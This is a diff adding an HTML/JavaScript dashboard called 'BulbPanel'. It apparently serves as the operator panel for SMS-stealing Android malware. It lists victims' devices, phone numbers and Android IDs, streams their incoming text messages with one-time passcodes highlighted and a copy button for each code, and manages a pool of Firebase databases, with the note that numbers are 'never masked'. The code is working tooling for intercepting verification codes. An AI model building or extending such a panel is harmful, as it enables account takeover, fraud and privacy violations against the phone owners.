@@ -1,0 +1,378 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1"/>
+<title>BulbPanel</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet"/>
+<style>
+:root{--bg:#050a08;--card:#0c1c16;--card2:#0a1612;--line:rgba(34,197,94,.22);--green:#22c55e;--green2:#16a34a;--text:#e8fff4;--muted:#7aab90;--dim:#4a7a62;--amber:#fbbf24;--red:#f87171}
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:var(--bg);color:var(--text);font-family:Inter,system-ui,sans-serif;min-height:100vh;padding-bottom:78px}
+header{position:sticky;top:0;z-index:20;background:rgba(5,10,8,.95);backdrop-filter:blur(12px);border-bottom:1px solid var(--line);padding:.7rem 1rem;display:flex;align-items:center;gap:.55rem}
+header h1{font-size:1.05rem;font-weight:800}
+.badge{font-size:.65rem;padding:.15rem .45rem;border-radius:999px;background:rgba(34,197,94,.15);color:var(--green);font-weight:700}
+.spacer{flex:1}
+header button,header a{background:transparent;border:1px solid var(--line);color:var(--muted);padding:.35rem .6rem;border-radius:.5rem;font-size:.7rem;cursor:pointer;text-decoration:none}
+.wrap{max-width:860px;margin:0 auto;padding:.85rem}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:.45rem;margin-bottom:.75rem}
+.stat{background:var(--card);border:1px solid var(--line);border-radius:.8rem;padding:.65rem}
+.stat .n{font-size:1.15rem;font-weight:800;color:var(--green)}.stat .l{font-size:.62rem;color:var(--muted)}
+.subtabs{display:flex;gap:.4rem;margin:.6rem 0 .7rem}
+.subtabs button{flex:1;padding:.55rem;border-radius:.7rem;border:1px solid var(--line);background:var(--card2);color:var(--muted);font-weight:700;font-size:.78rem;cursor:pointer}
+.subtabs button.active{background:rgba(34,197,94,.15);color:var(--green);border-color:rgba(34,197,94,.4)}
+.device{background:var(--card);border:1px solid var(--line);border-radius:.95rem;padding:.85rem .95rem;margin-bottom:.5rem}
+.num{font-size:1.12rem;font-weight:800;letter-spacing:.02em;cursor:pointer;word-break:break-all;color:var(--text)}
+.num:active{color:var(--green)}
+.aid{font-size:.66rem;color:var(--dim);font-family:ui-monospace,monospace;margin-top:.15rem;word-break:break-all}
+.tags{display:flex;gap:.3rem;margin-top:.35rem;flex-wrap:wrap}
+.tag{font-size:.6rem;font-weight:700;padding:.1rem .38rem;border-radius:5px}
+.tag.on{background:rgba(34,197,94,.2);color:var(--green)}.tag.off{background:rgba(248,113,113,.15);color:var(--red)}
+.tag.muted{background:rgba(122,171,144,.12);color:var(--muted)}
+.btn{background:var(--green2);color:#04140c;border:0;border-radius:.5rem;padding:.32rem .6rem;font-weight:700;font-size:.68rem;cursor:pointer}
+.btn.ghost{background:transparent;border:1px solid var(--line);color:var(--muted)}
+.btn.danger{background:rgba(248,113,113,.18);color:#fecaca;border:1px solid rgba(248,113,113,.3)}
+.btn-row{display:flex;gap:.3rem;margin-top:.5rem;flex-wrap:wrap}
+.live-item{background:var(--card);border:1px solid var(--line);border-radius:.85rem;padding:.75rem .85rem;margin-bottom:.45rem}
+.meta{font-size:.68rem;color:var(--dim)}.body{font-size:.85rem;line-height:1.4;margin-top:.25rem}
+.otp{display:inline-block;background:#fef08a;color:#422006;font-weight:800;padding:.05rem .28rem;border-radius:4px}
+.nav{position:fixed;bottom:0;left:0;right:0;background:rgba(8,16,12,.97);border-top:1px solid var(--line);display:flex;justify-content:center;padding:.28rem;z-index:30}
+.nav button{flex:1;max-width:140px;background:transparent;border:0;color:var(--dim);padding:.5rem;font-size:.72rem;font-weight:600;cursor:pointer;border-radius:.65rem}
+.nav button.active{color:var(--green);background:rgba(34,197,94,.12)}
+.panel{display:none}.panel.active{display:block}
+.modal{position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:50;display:none;align-items:flex-end;justify-content:center}
+.modal.open{display:flex}
+.sheet{background:#0c1c16;border-radius:1.15rem 1.15rem 0 0;width:100%;max-width:860px;max-height:92vh;overflow:auto;padding:1rem 1rem 2rem;border:1px solid var(--line)}
+.errbox{background:rgba(248,113,113,.1);border:1px solid rgba(248,113,113,.3);color:#fecaca;padding:.5rem .65rem;border-radius:.6rem;font-size:.74rem;margin-bottom:.45rem}
+input,textarea{width:100%;padding:.6rem .75rem;border-radius:.55rem;border:1px solid var(--line);background:var(--card2);color:var(--text);font-size:.86rem;margin-bottom:.4rem;font-family:inherit}
+textarea{min-height:90px;resize:vertical}
+.empty{text-align:center;color:var(--dim);padding:1.8rem 1rem;font-size:.86rem}
+.fb-chip{font-size:.7rem;padding:.35rem .55rem;background:var(--card2);border-radius:.45rem;border:1px solid var(--line);margin-bottom:.3rem}
+.countdown{display:inline-flex;align-items:center;justify-content:center;width:28px;height:28px;border-radius:50%;border:2px solid var(--green);color:var(--green);font-weight:800;font-size:.85rem;margin-left:.4rem;animation:pulse 1s ease-in-out infinite}
+@keyframes pulse{0%,100%{transform:scale(1);opacity:1}50%{transform:scale(1.08);opacity:.75}}
+.toast{position:fixed;top:14px;left:50%;transform:translateX(-50%);background:#14532d;color:#bbf7d0;padding:.45rem .9rem;border-radius:999px;font-size:.78rem;font-weight:700;z-index:99;display:none}
+.toast.show{display:block}
+</style>
+</head>
+<body>
+<div class="toast" id="toast"></div>
+<header>
+  <div style="width:28px;height:28px;border-radius:8px;background:linear-gradient(135deg,#16a34a,#0055a5);display:flex;align-items:center;justify-content:center">💡</div>
+  <h1>BulbPanel</h1>
+  <span class="badge">LIVE <span id="cd-head">5</span>s</span>
+  <div class="spacer"></div>
+  <button type="button" onclick="refreshNow()">Refresh</button>
+  <button type="button" onclick="openSettings()">Firebase</button>
+  <a href="/logout">Logout</a>
+</header>
+<div class="wrap">
+  <div class="stats">
+    <div class="stat"><div class="n" id="st-online">0</div><div class="l">Online</div></div>
+    <div class="stat"><div class="n" id="st-offline">0</div><div class="l">Offline</div></div>
+    <div class="stat"><div class="n" id="st-nums">0</div><div class="l">Numbers</div></div>
+    <div class="stat"><div class="n" id="st-msgs">0</div><div class="l">Live SMS</div></div>
+  </div>
+  <div id="errors"></div>
+  <div id="fb-status"></div>
+
+  <div id="panel-devices" class="panel active">
+    <div class="subtabs">
+      <button type="button" class="active" id="tab-online" onclick="setDevFilter('online')">Online</button>
+      <button type="button" id="tab-offline" onclick="setDevFilter('offline')">Offline</button>
+      <button type="button" id="tab-all" onclick="setDevFilter('all')">All</button>
+    </div>
+    <div id="device-list"></div>
+  </div>
+  <div id="panel-live" class="panel">
+    <div style="font-size:.7rem;font-weight:700;color:var(--dim);margin-bottom:.5rem;text-transform:uppercase;letter-spacing:.04em">● Live SMS · auto refresh</div>
+    <div id="live-list"></div>
+  </div>
+</div>
+<nav class="nav">
+  <button type="button" class="active" data-tab="devices" onclick="mainTab('devices')">Devices</button>
+  <button type="button" data-tab="live" onclick="mainTab('live')">Live SMS</button>
+  <button type="button" onclick="openSettings()">Firebase</button>
+</nav>
+
+<div class="modal" id="msg-modal" onclick="if(event.target===this)closeModal()">
+  <div class="sheet">
+    <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:.5rem">
+      <div>
+        <h2 id="sheet-title" style="font-size:1.05rem;font-weight:800;cursor:pointer" onclick="copySheetNum()" title="Click to copy"></h2>
+        <div id="sheet-sub" style="font-size:.72rem;color:var(--muted);margin-top:.2rem"></div>
+      </div>
+      <div style="display:flex;align-items:center;gap:.35rem">
+        <span class="countdown" id="sheet-cd">5</span>
+        <button class="btn ghost" type="button" onclick="closeModal()">Close</button>
+      </div>
+    </div>
+    <div id="sheet-msgs" style="margin-top:.75rem"></div>
+  </div>
+</div>
+
+<div class="modal" id="cfg-modal" onclick="if(event.target===this)closeCfg()">
+  <div class="sheet">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:.7rem">
+      <h2 style="font-size:1rem">Firebase sources</h2>
+      <button class="btn ghost" type="button" onclick="closeCfg()">Close</button>
+    </div>
+    <p style="font-size:.74rem;color:var(--muted);margin-bottom:.5rem">Numbers always full · never masked. Bulk paste one URL per line (optional <code>url|||secret</code>).</p>
+    <textarea id="fb-bulk" placeholder="https://proj1-default-rtdb.firebaseio.com&#10;https://proj2-default-rtdb.firebaseio.com|||SECRET"></textarea>
+    <input id="fb-url" placeholder="Or single URL"/>
+    <input id="fb-secret" placeholder="Secret (optional, single)"/>
+    <div style="display:flex;gap:.35rem;flex-wrap:wrap;margin-bottom:.6rem">
+      <button class="btn" type="button" onclick="addFb()">Add</button>
+      <button class="btn" type="button" onclick="bulkAdd()">Bulk add</button>
+      <button class="btn ghost" type="button" onclick="checkFb()">Test live</button>
+      <button class="btn danger" type="button" onclick="pruneFb()">Remove unreachable</button>
+    </div>
+    <div id="check-result"></div>
+    <div id="fb-list"></div>
+  </div>
+</div>
+
+<script>
+let STATE={devices:[],messages:[],errors:[],fb_status:[]};
+let DEV_FILTER='online';
+let sheetTimer=null, sheetSec=5, sheetCtx=null;
+const POLL=5;
+
+function toast(msg){
+  const t=document.getElementById('toast');
+  t.textContent=msg; t.classList.add('show');
+  setTimeout(()=>t.classList.remove('show'), 1400);
+}
+function esc(s){const d=document.createElement('div');d.textContent=s==null?'':String(s);return d.innerHTML}
+function copyText(t){navigator.clipboard.writeText(String(t||'')).then(()=>toast('Copied'));}
+function mainTab(name){
+  document.querySelectorAll('.panel').forEach(p=>p.classList.remove('active'));
+  document.querySelectorAll('.nav button').forEach(b=>b.classList.remove('active'));
+  document.getElementById('panel-'+name).classList.add('active');
+  const btn=document.querySelector('.nav button[data-tab="'+name+'"]');
+  if(btn) btn.classList.add('active');
+}
+function setDevFilter(f){
+  DEV_FILTER=f;
+  ['online','offline','all'].forEach(x=>{
+    document.getElementById('tab-'+x).classList.toggle('active', x===f);
+  });
+  renderDevices();
+}
+function highlightOtp(body,otp){
+  let h=esc(body||'');
+  if(otp) h=h.replace(esc(otp),'<span class="otp">'+esc(otp)+'</span>');
+  return h;
+}
+function render(){
+  const online=(STATE.devices||[]).filter(d=>d.online);
+  const offline=(STATE.devices||[]).filter(d=>!d.online);
+  document.getElementById('st-online').textContent=online.length;
+  document.getElementById('st-offline').textContent=offline.length;
+  document.getElementById('st-msgs').textContent=(STATE.messages||[]).length;
+  let ncount=0;(STATE.devices||[]).forEach(d=>ncount+=(d.numbers||[]).length);
+  document.getElementById('st-nums').textContent=ncount;
+
+  document.getElementById('errors').innerHTML=(STATE.errors||[]).map(e=>'<div class="errbox">'+esc(e)+'</div>').join('');
+  document.getElementById('fb-status').innerHTML=(STATE.fb_status||[]).map(s=>{
+    const ok=s.ok?'OK':'FAIL'; const col=s.ok?'var(--green)':'var(--red)';
+    return `<div class="fb-chip"><b style="color:${col}">${ok}</b> ${esc(s.label||s.url)} · ${s.devices||0} dev ${s.error?('· '+esc(s.error)):''}</div>`;
+  }).join('');
+  renderDevices();
+  renderLive();
+}
+function renderDevices(){
+  let list=STATE.devices||[];
+  if(DEV_FILTER==='online') list=list.filter(d=>d.online);
+  if(DEV_FILTER==='offline') list=list.filter(d=>!d.online);
+  const dl=document.getElementById('device-list');
+  if(!list.length){dl.innerHTML='<div class="empty">No devices in this tab.</div>';return}
+  dl.innerHTML=list.map(d=>{
+    const nums=d.numbers||[];
+    const numHtml=nums.length
+      ? nums.map(n=>`<div class="num" onclick='onNumberClick(${JSON.stringify(d.id)},${JSON.stringify(d.fb)},${JSON.stringify(n)})' title="Open messages · click copies">${esc(n)}</div>`).join('')
+      : `<div class="num" style="color:var(--muted);font-size:.95rem" onclick='onNumberClick(${JSON.stringify(d.id)},${JSON.stringify(d.fb)},${JSON.stringify(d.id)})'>No number · open by Android ID</div>`;
+    const st=d.online?'<span class="tag on">ONLINE</span>':'<span class="tag off">OFFLINE</span>';
+    return `<div class="device">
+      ${numHtml}
+      <div class="aid">Android ID: ${esc(d.android_id||d.id)}</div>
+      <div class="tags">${st}<span class="tag muted">${esc(d.name||'')}</span>
+        ${d.msg_count?`<span class="tag muted">${d.msg_count} SMS</span>`:''}</div>
+      <div class="btn-row">
+        <button class="btn" type="button" onclick='onNumberClick(${JSON.stringify(d.id)},${JSON.stringify(d.fb)},${JSON.stringify(nums[0]||d.id)})'>Messages</button>
+        <button class="btn ghost" type="button" onclick='copyText(${JSON.stringify(nums[0]||d.id)})'>Copy number</button>
+        <button class="btn danger" type="button" onclick='delDevice(${JSON.stringify(d.id)},${JSON.stringify(d.fb)})'>Delete</button>
+      </div>
+    </div>`;
+  }).join('');
+}
+function renderLive(){
+  const ll=document.getElementById('live-list');
+  const msgs=STATE.messages||[];
+  if(!msgs.length){ll.innerHTML='<div class="empty">No live messages yet.</div>';return}
+  ll.innerHTML=msgs.map(m=>{
+    const body=highlightOtp(m.body,m.otp);
+    return `<div class="live-item">
+      <div class="meta"><b style="color:var(--text);cursor:pointer" onclick='copyText(${JSON.stringify(m.number)})'>${esc(m.number)}</b>
+        · ${esc(m.sender||'SMS')} · ${esc(m.time||'')} · <span style="font-family:monospace">${esc((m.device_id||'').slice(0,10))}</span></div>
+      <div class="body">${body}</div>
+      <div class="btn-row">
+        ${m.otp?`<button class="btn" type="button" onclick='copyText(${JSON.stringify(m.otp)})'>Copy ${esc(m.otp)}</button>`:''}
+        <button class="btn ghost" type="button" onclick='onNumberClick(${JSON.stringify(m.device_id)},${JSON.stringify(m.fb)},${JSON.stringify(m.number)})'>Open</button>
+        <button class="btn danger" type="button" onclick='delMsg(${JSON.stringify(m.fb)},${JSON.stringify(m.device_id)},${JSON.stringify(m.key)})'>Delete</button>
+      </div>
+    </div>`;
+  }).join('');
+}
+function onNumberClick(id, fb, num){
+  if(num && String(num).match(/\d{10}/)) copyText(num);
+  openDevice(id, fb, num);
+}
+function copySheetNum(){
+  const t=document.getElementById('sheet-title').textContent;
+  if(t) copyText(t);
+}
+async function openDevice(id, fb, title){
+  sheetCtx={id, fb, title};
+  document.getElementById('sheet-title').textContent=title||id;
+  document.getElementById('sheet-sub').textContent='Android ID: '+id+' · auto-refresh';
+  document.getElementById('sheet-msgs').innerHTML='<div class="empty">Loading…</div>';
+  document.getElementById('msg-modal').classList.add('open');
+  startSheetCountdown();
+  await loadSheetMsgs();
+}
+async function loadSheetMsgs(){
+  if(!sheetCtx) return;
+  const {id, fb} = sheetCtx;
+  try{
+    const r=await fetch('/api/device/'+encodeURIComponent(id)+'/messages?fb='+encodeURIComponent(fb));
+    const d=await r.json();
+    if(!d.ok){document.getElementById('sheet-msgs').innerHTML='<div class="errbox">'+esc(d.error)+'</div>';return}
+    const nums=(d.numbers||[]).map(n=>esc(n)).join(', ')||'—';
+    // never hide — show whatever we have
+    if(d.numbers&&d.numbers.length){
+      document.getElementById('sheet-title').textContent=d.numbers[0];
+    }
+    document.getElementById('sheet-sub').textContent='Numbers: '+nums+' · Android ID: '+id;
+    if(!d.messages.length){document.getElementById('sheet-msgs').innerHTML='<div class="empty">No messages</div>';return}
+    document.getElementById('sheet-msgs').innerHTML=d.messages.map(m=>{
+      const body=highlightOtp(m.body,m.otp);
+      return `<div style="border-bottom:1px solid rgba(34,197,94,.1);padding:.6rem 0">
+        <div class="meta">${esc(m.sender)} · ${esc(m.time||'')}</div>
+        <div class="body">${body}</div>
+        <div class="btn-row" style="margin-top:.3rem">
+          ${m.otp?`<button class="btn" type="button" onclick='copyText(${JSON.stringify(m.otp)})'>Copy OTP</button>`:''}
+          <button class="btn danger" type="button" onclick='delMsg(${JSON.stringify(fb)},${JSON.stringify(id)},${JSON.stringify(m.key)})'>Delete</button>
+        </div>
+      </div>`;
+    }).join('');
+  }catch(e){
+    document.getElementById('sheet-msgs').innerHTML='<div class="errbox">'+esc(String(e))+'</div>';
+  }
+}
+function startSheetCountdown(){
+  stopSheetCountdown();
+  sheetSec=POLL;
+  document.getElementById('sheet-cd').textContent=String(sheetSec);
+  sheetTimer=setInterval(async ()=>{
+    sheetSec -= 1;
+    if(sheetSec<=0){
+      sheetSec=POLL;
+      document.getElementById('sheet-cd').textContent=String(sheetSec);
+      await loadSheetMsgs();
+    } else {
+      document.getElementById('sheet-cd').textContent=String(sheetSec);
+    }
+  }, 1000);
+}
+function stopSheetCountdown(){
+  if(sheetTimer){clearInterval(sheetTimer);sheetTimer=null}
+}
+function closeModal(){
+  stopSheetCountdown();
+  sheetCtx=null;
+  document.getElementById('msg-modal').classList.remove('open');
+}
+function openSettings(){document.getElementById('cfg-modal').classList.add('open');loadFbList()}
+function closeCfg(){document.getElementById('cfg-modal').classList.remove('open')}
+
+async function pull(){
+  try{
+    const r=await fetch('/api/state');
+    if(r.status===401){location.href='/login';return}
+    STATE=await r.json(); render();
+  }catch(e){}
+}
+async function refreshNow(){await fetch('/api/refresh',{method:'POST'});await pull();toast('Refreshed')}
+async function delDevice(id,fb){
+  if(!confirm('Delete device '+id+'?'))return;
+  const r=await fetch('/api/device/'+encodeURIComponent(id)+'?fb='+encodeURIComponent(fb),{method:'DELETE'});
+  const d=await r.json(); if(!d.ok) alert(d.error||'fail'); await refreshNow();
+}
+async function delMsg(fb,did,key){
+  if(!confirm('Delete SMS?'))return;
+  const r=await fetch('/api/message',{method:'DELETE',headers:{'Content-Type':'application/json'},body:JSON.stringify({fb,device_id:did,key})});
+  const d=await r.json(); if(!d.ok) alert(d.error||'fail');
+  if(sheetCtx) await loadSheetMsgs();
+  await pull();
+}
+async function loadFbList(){
+  const r=await fetch('/api/firebases'); const d=await r.json();
+  const box=document.getElementById('fb-list');
+  if(!d.firebases||!d.firebases.length){box.innerHTML='<div class="empty">No Firebase yet</div>';return}
+  box.innerHTML=d.firebases.map(f=>`<div class="device" style="cursor:default">
+    <div style="font-size:.78rem;word-break:break-all">${esc(f.url)}</div>
+    <div class="tags"><span class="tag muted">${f.has_secret?'secret':'no secret'}</span>
+    <button class="btn danger" type="button" onclick='delFb(${JSON.stringify(f.url)})'>Remove</button></div>
+  </div>`).join('');
+}
+async function addFb(){
+  const url=document.getElementById('fb-url').value.trim();
+  const secret=document.getElementById('fb-secret').value.trim();
+  if(!url){alert('URL required');return}
+  const r=await fetch('/api/firebases',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({url,secret})});
+  const d=await r.json(); if(!d.ok){alert(d.error);return}
+  document.getElementById('fb-url').value='';document.getElementById('fb-secret').value='';
+  loadFbList(); setTimeout(refreshNow,300);
+}
+async function bulkAdd(){
+  const raw=document.getElementById('fb-bulk').value.trim();
+  if(!raw){alert('Paste URLs');return}
+  const urls=raw.split(/\n+/).map(s=>s.trim()).filter(Boolean);
+  const r=await fetch('/api/firebases',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({urls})});
+  const d=await r.json(); if(!d.ok){alert(d.error);return}
+  toast('Added '+d.count); document.getElementById('fb-bulk').value='';
+  loadFbList(); setTimeout(refreshNow,400);
+}
+async function pruneFb(){
+  if(!confirm('Remove all Firebase that failed last check?'))return;
+  const r=await fetch('/api/firebases/prune',{method:'POST'});
+  const d=await r.json();
+  toast('Removed '+d.removed); loadFbList(); setTimeout(refreshNow,400);
+}
+async function checkFb(){
+  const url=document.getElementById('fb-url').value.trim()||(document.getElementById('fb-bulk').value.trim().split('\n')[0]||'');
+  const secret=document.getElementById('fb-secret').value.trim();
+  const box=document.getElementById('check-result');
+  box.innerHTML='Checking…';
+  const r=await fetch('/api/fb_check',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({url,secret})});
+  const d=await r.json();
+  if(!d.ok){box.innerHTML='<div class="errbox">'+esc(d.error)+'</div>';return}
+  box.innerHTML=`<div class="fb-chip"><b style="color:var(--green)">LIVE OK</b> · ${d.devices} devices · number <b>${esc(d.sample_number||'—')}</b> · ID <code>${esc(d.sample_android_id||'')}</code></div>`;
+}
+async function delFb(url){
+  await fetch('/api/firebases',{method:'DELETE',headers:{'Content-Type':'application/json'},body:JSON.stringify({url})});
+  loadFbList(); setTimeout(refreshNow,300);
+}
+
+// head countdown
+let headSec=POLL;
+setInterval(()=>{
+  headSec-=1; if(headSec<=0) headSec=POLL;
+  document.getElementById('cd-head').textContent=String(headSec);
+},1000);
+
+pull();
+setInterval(pull, POLL*1000);
+</script>
+</body>
+</html>
